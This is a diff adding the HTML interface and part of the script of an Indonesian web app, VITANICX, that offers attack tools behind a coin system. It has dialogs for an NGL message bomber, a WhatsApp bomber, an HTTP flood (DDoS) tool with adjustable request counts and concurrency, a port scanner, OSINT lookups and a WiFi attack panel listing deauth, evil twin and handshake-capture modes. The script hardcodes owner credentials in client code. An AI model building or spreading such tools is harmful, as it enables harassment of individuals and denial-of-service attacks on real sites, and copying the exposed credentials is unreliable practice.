+    <button class="dialog-close" onclick="document.getElementById('tgDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- NGL Bomber -->
+<div class="dialog-overlay" id="nglDlg">
+  <div class="dialog-box" style="max-width:440px;">
+    <i class="fas fa-envelope-open-text" style="color:var(--p3);"></i>
+    <h3>NGL BOMBER</h3>
+    <div class="iw" style="margin:12px 0 0;"><i class="fas fa-link"></i><input type="url" id="nglLink" class="input-field" placeholder="https://ngl.link/username" value="https://ngl.link/"></div>
+    <input type="text" id="nglMsg" class="input-field" placeholder="Pesan yang dikirim..." style="padding-left:16px;">
+    <div class="settings-panel">
+      <label><i class="fas fa-list-ol"></i> JUMLAH PESAN</label>
+      <select id="nglAmt" class="input-field" style="margin-bottom:0;"><option value="10">10x</option><option value="25">25x</option><option value="50">50x</option><option value="100">100x</option><option value="250">250x</option><option value="500">500x</option></select>
+      <label><i class="fas fa-tachometer-alt"></i> KECEPATAN</label>
+      <select id="nglSpeed" class="input-field" style="margin-bottom:0;"><option value="300">ULTRA FAST 300ms</option><option value="500">FAST 500ms</option><option value="1000">MEDIUM 1s</option><option value="2000">SLOW 2s</option></select>
+    </div>
+    <div class="prog-wrap"><div class="prog-fill" id="nglProg" style="width:0%"></div></div>
+    <div style="display:flex;gap:10px;">
+      <button class="btn-primary" id="nglStartBtn" onclick="startNGL()" style="flex:1;">START &nbsp;<span class="cost-badge">10</span></button>
+      <button class="btn-primary" id="nglStopBtn" onclick="stopNGL()" style="flex:1;display:none;background:linear-gradient(145deg,#330033,#1a001a);">■ STOP</button>
+    </div>
+    <div class="log-wrap" id="nglLog"></div>
+    <button class="dialog-close" onclick="document.getElementById('nglDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- WA Bomber -->
+<div class="dialog-overlay" id="waDlg">
+  <div class="dialog-box" style="max-width:440px;">
+    <i class="fab fa-whatsapp" style="color:#25d366;"></i>
+    <h3>WA BOMBER</h3>
+    <p style="color:var(--t2);font-family:'Share Tech Mono',monospace;font-size:.72rem;margin-bottom:10px;">Buka WA Web & kirim pesan ke target. Pastikan WA Web sudah login.</p>
+    <div class="iw" style="margin:12px 0 0;"><i class="fas fa-phone"></i><input type="text" id="waTarget" class="input-field" placeholder="+628xxxxxxxxxx"></div>
+    <input type="text" id="waMsg" class="input-field" placeholder="Pesan..." style="padding-left:16px;">
+    <div class="settings-panel">
+      <label><i class="fas fa-list-ol"></i> JUMLAH KIRIM</label>
+      <select id="waAmt" class="input-field" style="margin-bottom:0;"><option value="10">10x</option><option value="25">25x</option><option value="50">50x</option><option value="100">100x</option></select>
+    </div>
+    <div class="prog-wrap"><div class="prog-fill" id="waProg" style="width:0%"></div></div>
+    <button class="btn-primary" onclick="doWABomb()">BUKA WA WEB &nbsp;<span class="cost-badge">10</span></button>
+    <div id="waResult" style="margin-top:10px;font-family:'Share Tech Mono',monospace;font-size:.8rem;"></div>
+    <button class="dialog-close" onclick="document.getElementById('waDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- DDoS / HTTP Flood -->
+<div class="dialog-overlay" id="ddosDlg">
+  <div class="dialog-box" style="max-width:460px;">
+    <i class="fas fa-bolt" style="color:#ff4466;font-size:2rem;margin-bottom:8px;display:block;"></i>
+    <h3>HTTP FLOOD (DDoS)</h3>
+    <p style="color:var(--t2);font-family:'Share Tech Mono',monospace;font-size:.72rem;margin-bottom:10px;line-height:1.6;">Kirim banyak HTTP request ke target URL secara bersamaan.</p>
+    <div class="iw" style="margin:10px 0 0;"><i class="fas fa-globe"></i><input type="text" id="ddosTarget" class="input-field" placeholder="https://target-url.com"></div>
+    <div class="settings-panel">
+      <label>METHOD</label>
+      <select id="ddosMethod" class="input-field" style="margin-bottom:0;"><option value="GET">GET</option><option value="POST">POST</option><option value="HEAD">HEAD</option></select>
+      <label>JUMLAH REQUEST</label>
+      <select id="ddosCount" class="input-field" style="margin-bottom:0;"><option value="50">50 req</option><option value="100">100 req</option><option value="200">200 req</option><option value="500">500 req</option></select>
+      <label>CONCURRENCY (thread simultan)</label>
+      <select id="ddosConcur" class="input-field" style="margin-bottom:0;"><option value="5">5</option><option value="10">10</option><option value="20">20</option><option value="50">50</option></select>
+    </div>
+    <div class="ddos-stat">
+      <div class="ddos-stat-box"><div class="ddos-stat-val" id="dSent">0</div><div class="ddos-stat-lbl">SENT</div></div>
+      <div class="ddos-stat-box"><div class="ddos-stat-val" id="dOk" style="color:var(--green);">0</div><div class="ddos-stat-lbl">SUCCESS</div></div>
+      <div class="ddos-stat-box"><div class="ddos-stat-val" id="dErr" style="color:#ff4466;">0</div><div class="ddos-stat-lbl">ERROR</div></div>
+    </div>
+    <div class="prog-wrap"><div class="prog-fill" id="ddosProg" style="width:0%"></div></div>
+    <div style="display:flex;gap:8px;">
+      <button class="btn-primary" id="ddosStartBtn" onclick="startDDoS()" style="flex:1;">START &nbsp;<span class="cost-badge">10</span></button>
+      <button class="btn-primary" id="ddosStopBtn" onclick="stopDDoS()" style="flex:1;display:none;background:linear-gradient(145deg,#330000,#1a0000);">■ STOP</button>
+    </div>
+    <div class="ddos-log" id="ddosLog"></div>
+    <button class="dialog-close" onclick="stopDDoS();document.getElementById('ddosDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- Net Scanner -->
+<div class="dialog-overlay" id="netDlg">
+  <div class="dialog-box" style="max-width:440px;">
+    <i class="fas fa-wifi" style="color:var(--cyan);font-size:2rem;margin-bottom:8px;display:block;"></i>
+    <h3>NET SCANNER</h3>
+    <div class="iw" style="margin:10px 0;"><i class="fas fa-server"></i><input type="text" id="netTarget" class="input-field" placeholder="IP / Hostname / Domain"></div>
+    <div class="settings-panel">
+      <label>SCAN MODE</label>
+      <select id="netMode" class="input-field" style="margin-bottom:0;">
+        <option value="common">Common Ports (top 20)</option>
+        <option value="web">Web Ports (80,443,8080,8443...)</option>
+        <option value="all">Extended (top 50)</option>
+      </select>
+    </div>
+    <div class="prog-wrap"><div class="prog-fill" id="netProg" style="width:0%"></div></div>
+    <button class="btn-primary" id="netScanBtn" onclick="startNetScan()">SCAN &nbsp;<span class="cost-badge">10</span></button>
+    <div class="net-results" id="netResults"></div>
+    <button class="dialog-close" onclick="document.getElementById('netDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- OSINT -->
+<div class="dialog-overlay" id="osintDlg">
+  <div class="dialog-box" style="max-width:440px;">
+    <i class="fas fa-eye" style="color:var(--p3);font-size:2rem;margin-bottom:8px;display:block;"></i>
+    <h3>OSINT LOOKUP</h3>
+    <div class="settings-panel" style="margin-bottom:10px;">
+      <label>TIPE LOOKUP</label>
+      <select id="osintType" class="input-field" style="margin-bottom:0;" onchange="updateOsintPlaceholder()">
+        <option value="ip">IP Address</option>
+        <option value="domain">Domain / Website</option>
+        <option value="email">Email (Hunter.io)</option>
+        <option value="username">Username (Sosmed)</option>
+      </select>
+    </div>
+    <div class="iw"><i class="fas fa-search"></i><input type="text" id="osintQuery" class="input-field" placeholder="Masukkan IP address..."></div>
+    <div class="prog-wrap"><div class="prog-fill" id="osintProg" style="width:0%"></div></div>
+    <button class="btn-primary" onclick="runOSINT()">LOOKUP &nbsp;<span class="cost-badge">10</span></button>
+    <div id="osintResult"></div>
+    <button class="dialog-close" onclick="document.getElementById('osintDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- WiFi Attack -->
+<div class="dialog-overlay" id="wifiDlg">
+  <div class="dialog-box" style="max-width:460px;">
+    <i class="fas fa-broadcast-tower" style="color:var(--gold);font-size:2rem;margin-bottom:8px;display:block;"></i>
+    <h3>WIFI ATTACK</h3>
+    <p style="color:var(--t2);font-family:'Share Tech Mono',monospace;font-size:.72rem;margin-bottom:12px;line-height:1.6;">Scan & serang jaringan WiFi target. Pilih jaringan lalu pilih mode serangan.</p>
+    <button class="btn-primary" onclick="scanWifi()" style="margin-bottom:10px;">📡 SCAN JARINGAN</button>
+    <div id="wifiNetList" style="margin-bottom:10px;"></div>
+    <div id="wifiAtkPanel" style="display:none;">
+      <div style="font-family:'Share Tech Mono',monospace;font-size:.8rem;color:var(--p3);margin-bottom:8px;">TARGET: <span id="wifiTargetSSID" style="color:var(--w);"></span></div>
+      <div class="settings-panel">
+        <label>ATTACK MODE</label>
+        <select id="wifiMode" class="input-field" style="margin-bottom:0;">
+          <option value="deauth">Deauthentication Flood</option>
+          <option value="pmkid">PMKID Capture</option>
+          <option value="handshake">Handshake Capture</option>
+          <option value="evil_twin">Evil Twin AP</option>
+          <option value="dict">Dictionary Attack</option>
+        </select>
+        <label>DURASI SERANGAN</label>
+        <select id="wifiDuration" class="input-field" style="margin-bottom:0;">
+          <option value="10">10 detik</option><option value="30">30 detik</option><option value="60">60 detik</option><option value="120">120 detik</option>
+        </select>
+      </div>
+      <div class="prog-wrap"><div class="prog-fill" id="wifiProg" style="width:0%"></div></div>
+      <div style="display:flex;gap:8px;">
+        <button class="btn-primary" id="wifiStartBtn" onclick="startWifiAtk()" style="flex:1;border-color:var(--gold2);">MULAI SERANGAN &nbsp;<span class="cost-badge">10</span></button>
+        <button class="btn-primary" id="wifiStopBtn" onclick="stopWifiAtk()" style="flex:1;display:none;background:linear-gradient(145deg,#2a1a00,#1a1000);">■ STOP</button>
+      </div>
+      <div class="wifi-atk-log" id="wifiLog"></div>
+    </div>
+    <button class="dialog-close" onclick="stopWifiAtk();document.getElementById('wifiDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- Redeem Code -->
+<div class="dialog-overlay" id="redeemDlg">
+  <div class="dialog-box">
+    <i class="fas fa-gift" style="color:var(--gold);"></i>
+    <h3>REDEEM CODE</h3>
+    <p style="color:var(--t2);font-size:.78rem;font-family:'Share Tech Mono',monospace;margin:8px 0 14px;">Masukkan kode untuk mendapatkan coin gratis!</p>
+    <div class="iw"><i class="fas fa-hashtag"></i><input type="text" id="redeemInput" class="input-field" placeholder="Masukkan kode..." style="text-transform:uppercase;" oninput="this.value=this.value.toUpperCase()"></div>
+    <button class="btn-primary" onclick="doRedeem()" style="background:linear-gradient(145deg,#3a2800,#1a1000);border-color:var(--gold2);">REDEEM</button>
+    <div id="redeemResult" style="margin-top:12px;font-family:'Share Tech Mono',monospace;font-size:.82rem;min-height:20px;"></div>
+    <button class="dialog-close" onclick="document.getElementById('redeemDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- Avatar Picker -->
+<div class="dialog-overlay" id="avatarDlg">
+  <div class="dialog-box" style="max-width:400px;">
+    <i class="fas fa-user-circle" style="color:var(--p3);"></i>
+    <h3>PILIH / UPLOAD LOGO AKUN</h3>
+    <!-- Upload from gallery -->
+    <div style="margin:12px 0;background:rgba(10,0,28,.8);border:1px dashed var(--b2);border-radius:14px;padding:14px;text-align:center;cursor:pointer;" onclick="document.getElementById('avatarFileInput').click()">
+      <i class="fas fa-image" style="color:var(--p3);font-size:1.5rem;margin-bottom:6px;display:block;"></i>
+      <div style="font-family:'Share Tech Mono',monospace;font-size:.75rem;color:var(--t2);">TAP UNTUK UPLOAD DARI GALERI</div>
+      <div style="font-size:.68rem;color:#664488;margin-top:4px;">JPG / PNG / GIF</div>
+    </div>
+    <input type="file" id="avatarFileInput" accept="image/*" style="display:none;" onchange="handleAvatarUpload(event)">
+    <div style="font-family:'Share Tech Mono',monospace;font-size:.72rem;color:var(--p3);margin:10px 0 6px;text-align:left;">ATAU PILIH IKON:</div>
+    <div class="av-grid" id="avGrid"></div>
+    <button class="dialog-close" onclick="document.getElementById('avatarDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- Game Dialog -->
+<div class="dialog-overlay" id="gameDlg">
+  <div class="dialog-box" style="max-width:420px;padding:16px 14px;">
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;">
+      <h3 id="gameTitle" style="margin-bottom:0;">GAME</h3>
+      <div style="font-family:'Share Tech Mono',monospace;font-size:.75rem;color:var(--gold);">SCORE: <span id="gameScore">0</span></div>
+    </div>
+    <div id="gameArea" style="touch-action:none;"></div>
+    <div id="gameMsg" style="text-align:center;font-family:'Share Tech Mono',monospace;font-size:.85rem;margin:10px 0;min-height:24px;"></div>
+    <div style="display:flex;gap:8px;margin-top:8px;">
+      <button class="btn-primary" onclick="restartCurrentGame()" style="flex:1;">RESTART</button>
+      <button class="dialog-close" onclick="stopCurrentGame();document.getElementById('gameDlg').classList.remove('active')" style="flex:1;margin-top:0;">KELUAR</button>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ CHAT AI PAGE ═══ -->
+<div class="page" id="chatPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title" style="background:linear-gradient(90deg,#ff69b4,var(--p3));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;">VITA</div>
+    <div class="header-icons"><div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div></div>
+  </div>
+  <div style="background:linear-gradient(90deg,rgba(255,105,180,.1),rgba(80,0,160,.2));padding:8px 16px;border-bottom:1px solid rgba(255,105,180,.2);display:flex;align-items:center;gap:10px;">
+    <div style="width:36px;height:36px;background:linear-gradient(135deg,#ff69b4,#b347ff);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:1.2remhadow:0 0 14px rgba(255,105,180,.4);"></div>
+    <div><div style="font-family:'Orbitron',monospace;font-size:.75rem;color:#ff69b4;">VITA AI</div>⚡<div style="font-family:'Share Tech Mono',monospace;font-size:.65rem;color:var(--t2);">● Online • Siap menemanimu~</div></div>
+    <div style="margin-left:auto;font-family:'Share Tech Mono',monospace;font-size:.65rem;color:var(--t2);">Powered by Celow</div>
+  </div>
+  <div style="display:flex;flex-direction:column;height:calc(100vh - 140px);">
+    <div id="chatMessages" style="flex:1;overflow-y:auto;padding:14px 12px;display:flex;flex-direction:column;gap:12px;">
+      <!-- Pesan awal -->
+      <div style="display:flex;gap:10px;align-items:flex-end;">
+        <div style="width:32px;height:32px;background:linear-gradient(135deg,#ff69b4,#b347ff);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:1rem;flex-shrink:0;">⚡</div>
+        <div style="background:rgba(255,105,180,.12);border:1px solid rgba(255,105,180,.3);border-radius:18px 18px 18px 4px;padding:12px 14px;max-width:78%;font-family:'Rajdhani',sans-serif;font-size:.9rem;color:var(--w2);line-height:1.5;">
+          Haii~ aku Vita! 💕 Seneng banget bisa ngobrol sama kamu nih~ Ada yang bisa aku bantu atau cuma mau cerita-cerita aja juga boleh lho~ ✨
+        </div>
+      </div>
+    </div>
+    <!-- Typing indicator -->
+    <div id="vitaTyping" style="display:none;padding:0 12px 8px;display:flex;gap:10px;align-items:center;">
+      <div style="width:32px;height:32px;background:linear-gradient(135deg,#ff69b4,#b347ff);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:1rem;">⚡</div>
+      <div style="background:rgba(255,105,180,.12);border:1px solid rgba(255,105,180,.3);border-radius:18px;padding:10px 14px;">
+        <span style="display:inline-flex;gap:4px;">
+          <span style="width:7px;height:7px;background:#ff69b4;border-radius:50%;animation:typingDot .8s infinite;"></span>
+          <span style="width:7px;height:7px;background:#ff69b4;border-radius:50%;animation:typingDot .8s .2s infinite;"></span>
+          <span style="width:7px;height:7px;background:#ff69b4;border-radius:50%;animation:typingDot .8s .4s infinite;"></span>
+        </span>
+      </div>
+    </div>
+    <!-- Input area -->
+    <div style="padding:10px 12px;background:rgba(6,0,16,.97);border-top:1px solid rgba(255,105,180,.2);display:flex;gap:8px;align-items:flex-end;">
+      <div style="flex:1;">
+        <input type="text" id="chatInput" placeholder="Tulis pesan ke Vita~" style="width:100%;background:rgba(20,0,40,.8);border:1px solid rgba(255,105,180,.3);border-radius:20px;padding:12px 16px;font-family:'Rajdhani',sans-serif;font-size:.9rem;color:var(--w2);outline:none;" onkeydown="if(event.key==='Enter')sendChat()">
+      </div>
+      <button onclick="sendChat()" style="width:42px;height:42px;background:linear-gradient(135deg,#ff69b4,#b347ff);border:none;border-radius:50%;cursor:pointer;display:flex;align-items:center;justify-content:center;font-size:1.1rem;box-shadow:0 0 14px rgba(255,105,180,.4);flex-shrink:0;">➤</button>
+    </div>
+  </div>
+  <!-- Gemini API Key Panel -->
+  <div id="geminiKeyPanel" style="position:fixed;bottom:0;left:0;right:0;background:rgba(8,0,22,.98);border-top:1px solid rgba(255,105,180,.3);padding:12px;z-index:100;display:none;">
+    <div style="font-family:'Share Tech Mono',monospace;font-size:.72rem;color:#ff69b4;margin-bottom:8px;">🔑 Masukkan API Key:</div>
+    <div style="display:flex;gap:8px;">
+      <input type="text" id="geminiKeyInput" placeholder="AIza..." style="flex:1;background:rgba(20,0,40,.8);border:1px solid rgba(255,105,180,.3);border-radius:12px;padding:10px 14px;font-family:'Share Tech Mono',monospace;font-size:.8rem;color:var(--w2);outline:none;">
+      <button onclick="saveGeminiKey()" style="background:linear-gradient(135deg,#ff69b4,#b347ff);border:none;border-radius:12px;padding:10px 16px;font-family:'Orbitron',monospace;font-size:.7rem;color:#fff;cursor:pointer;">SIMPAN</button>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ RULES PAGE ═══ -->
+<div class="page" id="rulesPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">RULES</div>
+    <div class="header-icons"><div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div></div>
+  </div>
+  <div class="main-content" style="padding-top:16px;">
+    <div class="glow-card">
+      <div style="text-align:center;margin-bottom:16px;">
+        <div style="font-size:2rem;">⚖️</div>
+        <div style="font-family:'Orbitron',monospace;font-size:1rem;font-weight:800;letter-spacing:3px;background:linear-gradient(90deg,var(--w),var(--p3),var(--neon));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;margin-top:6px;">PERATURAN VITANICX</div>
+        <div style="font-family:'Share Tech Mono',monospace;font-size:.7rem;color:var(--t2);margin-top:4px;">Baca & patuhi peraturan berikut</div>
+      </div>
+      <div style="display:flex;flex-direction:column;gap:12px;">
+        <div style="background:rgba(10,0,28,.8);border:1px solid rgba(102,0,204,.4);border-left:3px solid var(--neon);border-radius:12px;padding:13px 14px;">
+          <div style="font-family:'Orbitron',monospace;font-size:.72rem;color:var(--neon);margin-bottom:5px;">01 · TANGGUNG JAWAB PENGGUNA</div>
+          <div style="font-family:'Rajdhani',sans-serif;font-size:.88rem;color:var(--t2);line-height:1.6;">Semua tools di VITANICX digunakan atas tanggung jawab pengguna sepenuhnya. Developer tidak bertanggung jawab atas penyalahgunaan fitur.</div>
+        </div>
+        <div style="background:rgba(10,0,28,.8);border:1px solid rgba(102,0,204,.4);border-left:3px solid var(--p3);border-radius:12px;padding:13px 14px;">
+          <div style="font-family:'Orbitron',monospace;font-size:.72rem;color:var(--p3);margin-bottom:5px;">02 · LARANGAN KERAS</div>
+          <div style="font-family:'Rajdhani',sans-serif;font-size:.88rem;color:var(--t2);line-height:1.6;">Dilarang menggunakan tools untuk menyerang infrastruktur pemerintah, rumah sakit, atau layanan publik penting. Pelanggaran = banned permanen.</div>
+        </div>
+        <div style="background:rgba(10,0,28,.8);border:1px solid rgba(102,0,204,.4);border-left:3px solid var(--gold);border-radius:12px;padding:13px 14px;">
+          <div style="font-family:'Orbitron',monospace;font-size:.72rem;color:var(--gold);margin-bottom:5px;">03 · PRIVASI & DATA</div>
+          <div style="font-family:'Rajdhani',sans-serif;font-size:.88rem;color:var(--t2);line-height:1.6;">Jangan sebar data pribadi orang lain yang didapat dari tools OSINT atau IP Tracker. Hormati privasi sesama.</div>
+        </div>
+        <div style="background:rgba(10,0,28,.8);border:1px solid rgba(102,0,204,.4);border-left:3px solid var(--cyan);border-radius:12px;padding:13px 14px;">
+          <div style="font-family:'Orbitron',monospace;font-size:.72rem;color:var(--cyan);margin-bottom:5px;">04 · AKUN & COIN</div>
+          <div style="font-family:'Rajdhani',sans-serif;font-size:.88rem;color:var(--t2);line-height:1.6;">Dilarang berbagi akun dengan orang lain. Coin tidak dapat ditukar dengan uang nyata. Jangan hack/cheat sistem coin.</div>
+        </div>
+        <div style="background:rgba(10,0,28,.8);border:1px solid rgba(102,0,204,.4);border-left:3px solid var(--green);border-radius:12px;padding:13px 14px;">
+          <div style="font-family:'Orbitron',monospace;font-size:.72rem;color:var(--green);margin-bottom:5px;">05 · ETIKA PENGGUNAAN</div>
+          <div style="font-family:'Rajdhani',sans-serif;font-size:.88rem;color:var(--t2);line-height:1.6;">Gunakan VITANICX untuk belajar, riset, dan edukasi keamanan siber. Hormati sesama pengguna.</div>
+        </div>
+        <div style="background:rgba(10,0,28,.8);border:1px solid rgba(102,0,204,.4);border-left:3px solid #ff4466;border-radius:12px;padding:13px 14px;">
+          <div style="font-family:'Orbitron',monospace;font-size:.72rem;color:#ff4466;margin-bottom:5px;">06 · SANKSI PELANGGARAN</div>
+          <div style="font-family:'Rajdhani',sans-serif;font-size:.88rem;color:var(--t2);line-height:1.6;">Pelanggaran rules akan berakibat: peringatan → suspend akun → banned permanen. Keputusan Owner bersifat final.</div>
+        </div>
+        <div style="background:linear-gradient(135deg,rgba(60,0,120,.4),rgba(20,0,60,.6));border:1px solid var(--b2);border-radius:12px;padding:13px 14px;text-align:center;">
+          <div style="font-family:'Share Tech Mono',monospace;font-size:.72rem;color:var(--p3);">Dengan menggunakan VITANICX, kamu telah menyetujui semua peraturan di atas. Happy hacking! ⚡</div>
+        </div>
+      </div>
+    </div>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+</div>
+
+<!-- ═══ DEVELOPER PAGE ═══ -->
+<div class="page" id="devPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">DEVELOPER INFO</div>
+    <div class="header-icons"><div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div></div>
+  </div>
+  <div class="main-content" style="padding-top:16px;">
+    <div class="glow-card" style="text-align:center;margin-bottom:14px;">
+      <div style="width:90px;height:90px;background:linear-gradient(135deg,var(--p2),var(--neon));border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:2.5rem;margin:0 auto 14px;box-shadow:0 0 30px var(--glow);">⚡</div>
+      <div style="font-family:'Orbitron',monospace;font-size:1.2rem;font-weight:800;letter-spacing:3px;background:linear-gradient(90deg,var(--w),var(--p3),var(--neon));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;">Celow</div>
+      <div class="badge badge-owner" style="margin-top:8px;font-size:.75rem;">⚡ OWNER & DEVELOPER</div>
+      <div style="font-family:'Share Tech Mono',monospace;font-size:.72rem;color:var(--t2);margin-top:10px;line-height:1.7;">Creator of VITANICX<br>Cyber Security Enthusiast<br>Full Stack Developer</div>
+    </div>
+    <div class="glow-card">
+      <div class="sect"><i class="fas fa-info-circle"></i> APP INFO</div>
+      <div style="font-family:'Share Tech Mono',monospace;font-size:.78rem;display:flex;flex-direction:column;gap:8px;">
+        <div class="d-row"><span class="d-label">APP NAME</span><span class="d-val">VITANICX</span></div>
+        <div class="d-row"><span class="d-label">VERSION</span><span class="d-val">V2.0</span></div>
+        <div class="d-row"><span class="d-label">RELEASE</span><span class="d-val">2026</span></div>
+        <div class="d-row"><span class="d-label">PLATFORM</span><span class="d-val">Web App (PWA)</span></div>
+        <div class="d-row"><span class="d-label">TECH STACK</span><span class="d-val">HTML • CSS </span></div>
+        <div class="d-row"><span class="d-label">PURPOSE</span><span class="d-val">Cyber Security Tools</span></div>
+      </div>
+    </div>
+    <div class="glow-card">
+      <div class="sect"><i class="fas fa-link"></i> KONTAK & SOSMED</div>
+      <div style="display:flex;flex-direction:column;gap:10px;">
+        <button class="btn-large" onclick="window.open('https://tiktok.com/@apk_bug777','_blank')" style="border-color:#69c9d0;"><i class="fab fa-tiktok" style="color:#69c9d0;"></i>TIKTOK</button>
+        <button class="btn-large" onclick="window.open('https://whatsapp.com/channel/0029VbC6gKq6WaKihBxtzx38','_blank')" style="border-color:#25d366;"><i class="fab fa-whatsapp" style="color:#25d366;"></i>WHATSAPP CHANNEL</button>
+        <button class="btn-large" onclick="window.open('https://youtube.com/@celow788?si=xLqqP4c7YpBaKOtM','_blank')" style="border-color:#ff0000;"><i class="fab fa-youtube" style="color:#ff0000;"></i>YOUTUBE</button>
+      </div>
+    </div>
+    <div style="background:rgba(10,0,28,.8);border:1px solid rgba(102,0,204,.3);border-radius:14px;padding:14px;text-align:center;margin-bottom:14px;">
+      <div style="font-family:'Share Tech Mono',monospace;font-size:.72rem;color:var(--p3);line-height:1.8;">Vitanicx - Celow<br><span style="color:var(--t2);">All rights reserved. Unauthorized use prohibited.</span></div>
+    </div>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+</div>
+<script>
+// ═══════════════ DATA ═══════════════
+const OWNER={username:'RezzVip',password:'766104',expiry:'9999-09-09',coins:999999,role:'OWNER',avatar:'⚡'};
+const DEFAULT_REDEEM={'XL56':{coins:20,used:[]},'ZX45':{coins:50,used:[]},'5VB4':{coins:100,used:[]},'78XV':{coins:999,used:[]}};
+let users=JSON.parse(localStorage.getItem('vtx_users_v2'))||[];
+let redeemData=JSON.parse(localStorage.getItem('vtx_redeem'))||{...DEFAULT_REDEEM};
+let currentUser=null;
+let expiryTimer=null;
+let bugMode='number';
+let passRevealed=false;
+let nglRunning=false,nglStopped=false;
+let ddosRunning=false,ddosStopped=false;
+let wifiRunning=false,wifiStopped=false;
+let currentGame=null;
+
+// Pre-seed owner
+(function(){if(!users.find(u=>u.username===OWNER.username)){users.push({...OWNER});save();}})();
+
+function save(){localStorage.setItem('vtx_users_v2',JSON.stringify(users));}
+function saveRedeem(){localStorage.setItem('vtx_redeem',JSON.stringify(redeemData));}
+function getUnlocked(){if(!currentUser)return[];return JSON.parse(localStorage.getItem('vtx_ul_'+currentUser.username)||'[]');}
+function setUnlocked(arr){if(!currentUser)return;localStorage.setItem('vtx_ul_'+currentUser.username,JSON.stringify(arr));}
+
+// ═══════════════ INIT ═══════════════
+const statuses=['INITIALIZING...','LOADING MODULES...','DECRYPTING DATA...','CONNECTING...','READY.'];
+let si=0;const stEl=document.getElementById('llStatus');
+const stInt=setInterval(()=>{si++;if(si<statuses.length&&stEl)stEl.textContent=statuses[si];},700);
+
+function doHideLoader(){
+  try{clearInterval(stInt);}catch(e){}
+  try{
+    let loader=document.getElementById('loginLoader');
+    if(loader&&loader.style.display!=='none'){
+      loader.classList.add('hide');
+      setTimeout(()=>{loader.style.display='none';},700);
+    }
+  }catch(e){}
+  try{
+    let saved=localStorage.getItem('vtx_session_v2');
+    if(saved){
+      let cu=JSON.parse(saved);
+      let isO=cu.username===OWNER.username&&cu.password===OWNER.password;
+      let exists=isO?{...OWNER}:users.find(u=>u.username===cu.username&&u.password===cu.password);
+      if(exists){currentUser={...exists};goHome();}
+      else localStorage.removeItem('vtx_session_v2');
+    }
+  }catch(e){localStorage.removeItem('vtx_session_v2');}
+}
+let loaderDone=false;
+function safeHideLoader(){if(loaderDone)return;loaderDone=true;doHideLoader();}
+window.addEventListener('load',()=>setTimeout(safeHideLoader,2000));
+setTimeout(safeHideLoader,5000);
+
+// ═══════════════ TOAST ═══════════════
+let toastTimer;
+function toast(msg,type='red'){
+  let t=document.getElementById('toast');
+  t.className='show'+(type==='green'?' green':type==='cyan'?' cyan':'');
+  t.textContent=msg;clearTimeout(toastTimer);
+  toastTimer=setTimeout(()=>t.classList.remove('show'),2500);
+}
+
+// ═══════════════ DIALOG ═══════════════
+function showDialog(msg,type='ok'){
+  let dlg=document.getElementById('dialog');
+  let icon=document.getElementById('dialogIcon');
+  document.getElementById('dialogMsg').textContent=msg;
+  icon.className=type==='ok'?'fas fa-check-circle':'fas fa-exclamation-triangle';
+  icon.style.color=type==='ok'?'var(--green)':'var(--p3)';
+  let p=document.getElementById('dialogProg');p.style.width='0%';
+  dlg.classList.add('active');
+  setTimeout(()=>p.style.width='100%',50);
+}
+function animateProg(id,duration,cb){
+  let el=document.getElementById(id);if(!el)return;
+  el.style.width='0%';
+  let start=Date.now();
+  function step(){let pct=Math.min(100,((Date.now()-start)/duration)*100);el.style.width=pct+'%';if(pct<100)requestAnimationFrame(step);else if(cb)cb();}
+  requestAnimationFrame(step);
+}
+
+// ═══════════════ PAGES ═══════════════
+function showPage(id){
+  if(!currentUser&&id!=='authPage'){logout();return;}
+  document.querySelectorAll('.page').forEach(p=>p.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  updateCoinDisplays();
+  if(id==='coinPage')loadQuiz();
